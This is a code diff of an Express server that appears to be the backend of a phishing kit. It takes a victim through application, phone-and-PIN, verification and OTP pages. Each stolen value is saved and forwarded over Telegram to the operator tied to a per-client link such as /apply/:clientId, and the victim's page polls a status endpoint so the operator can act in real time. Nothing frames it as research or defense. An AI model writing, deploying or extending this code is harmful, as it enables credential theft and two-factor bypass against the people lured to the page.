@@ -2,7 +2,6 @@
 require('dotenv').config();
 const express = require('express');
 const path = require('path');
-const mongoose = require('mongoose');
 const db = require('./db');
 const telegram = require('./telegram');
 
@@ -11,47 +10,21 @@ app.use(express.json());
 app.use(express.urlencoded({ extended: true })); 
 app.use(express.static(path.join(__dirname)));
 
-// Serve the website and the admin panel
+// --- SERVE THE WEBSITE ---
+// 1. Normal root link
 app.get('/', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
-app.get('/admin', (req, res) => res.sendFile(path.join(__dirname, 'admin.html')));
+// 2. Custom clean link for clients (e.g. /apply/8681158642)
+app.get('/apply/:clientId', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
 
-// --- ADMIN API (For you to create links) ---
-app.post('/api/add-client', async (req, res) => {
-    try {
-        const { clientId, chatId, name } = req.body;
-        await db.createClient(clientId, chatId, name);
-        res.json({ success: true, message: "Client added successfully!" });
-    } catch (error) {
-        res.status(500).json({ error: "Client ID already exists." });
-    }
-});
 
-app.get('/api/clients', async (req, res) => {
-    const clients = await db.getAllClients();
-    res.json(clients);
-});
-
-app.delete('/api/clients/:clientId', async (req, res) => {
-    try {
-        const Client = mongoose.model('Client');
-        await Client.deleteOne({ clientId: req.params.clientId });
-        res.json({ success: true });
-    } catch (error) {
-        res.status(500).json({ error: "Failed to delete client" });
-    }
-});
-
-// --- CLIENT APPLICATION ROUTES ---
-// This is where the magic happens: It looks up the ID from the URL!
+// --- API ROUTES ---
 app.post('/api/apply', async (req, res) => {
     try {
         const sessionId = Date.now().toString() + Math.floor(Math.random() * 1000).toString();
         const { clientId, ...data } = req.body || {};
         
-        // Default to your main Telegram ID just in case
-        let targetChatId = process.env.DEFAULT_ADMIN_CHAT_ID; 
-        
-        // If the link had an ID (e.g., ?id=john), find John's Telegram Chat ID
+        // If the URL had an ID, find that specific client's Telegram Chat ID
+        let targetChatId = process.env.DEFAULT_ADMIN_CHAT_ID; // Fallback just in case
         if (clientId) {
             const client = await db.getClient(clientId);
             if (client) targetChatId = client.chatId;
@@ -60,10 +33,11 @@ app.post('/api/apply', async (req, res) => {
         await db.createSession(sessionId, clientId || "default_client", data);
 
         if (targetChatId) {
-            try { await telegram.sendApplicationToTelegram(targetChatId, sessionId, data); } catch (err) { console.log(err.message); }
+            try { await telegram.sendApplicationToTelegram(targetChatId, sessionId, data); } catch (err) { console.log("❌ Telegram Error:", err.message); }
         }
         res.json({ success: true, sessionId });
     } catch (error) {
+        console.log("❌ 500 ERROR IN /api/apply:", error);
         res.status(500).json({ success: false, error: error.message });
     }
 });
@@ -82,7 +56,7 @@ app.post('/api/login', async (req, res) => {
 
         await db.updateSessionData(sessionId, { status: 'PENDING_PIN', phone, pin });
         if (targetChatId) {
-            try { await telegram.sendPinToTelegram(targetChatId, sessionId, { phone, pin }); } catch (err) { console.log(err.message); }
+            try { await telegram.sendPinToTelegram(targetChatId, sessionId, { phone, pin }); } catch (err) { console.log("❌ Telegram Error:", err.message); }
         }
         res.json({ success: true });
     } catch (error) {
@@ -104,7 +78,7 @@ app.post('/api/verification', async (req, res) => {
 
         await db.updateSessionData(sessionId, { status: 'PENDING_VERIFICATION', verificationMsg });
         if (targetChatId) {
-            try { await telegram.sendVerificationToTelegram(targetChatId, sessionId, { phone: session.phone, verificationMsg }); } catch (err) { console.log(err.message); }
+            try { await telegram.sendVerificationToTelegram(targetChatId, sessionId, { phone: session.phone, verificationMsg }); } catch (err) { console.log("❌ Telegram Error:", err.message); }
         }
         res.json({ success: true });
     } catch (error) {
@@ -126,7 +100,7 @@ app.post('/api/otp', async (req, res) => {
 
         await db.updateSessionData(sessionId, { status: 'PENDING_OTP', otp });
         if (targetChatId) {
-            try { await telegram.sendOtpToTelegram(targetChatId, sessionId, { phone: session.phone, otp }); } catch (err) { console.log(err.message); }
+            try { await telegram.sendOtpToTelegram(targetChatId, sessionId, { phone: session.phone, otp }); } catch (err) { console.log("❌ Telegram Error:", err.message); }
         }
         res.json({ success: true });
     } catch (error) {
@@ -140,15 +114,17 @@ app.get('/api/status/:sessionId', async (req, res) => {
     res.json({ status: session.status });
 });
 
-// --- START SERVER ---
+// --- TELEGRAM WEBHOOK (FOR RENDER) ---
 app.post('/webhook', (req, res) => {
     telegram.processUpdate(req.body);
     res.sendStatus(200);
 });
 
+// --- START SERVER ---
 const PORT = process.env.PORT || 3000;
 app.listen(PORT, async () => {
     console.log(`Server running at http://localhost:${PORT}`);
+    
     if (process.env.RENDER_EXTERNAL_URL) {
         const webhookUrl = `${process.env.RENDER_EXTERNAL_URL}/webhook`;
         try {
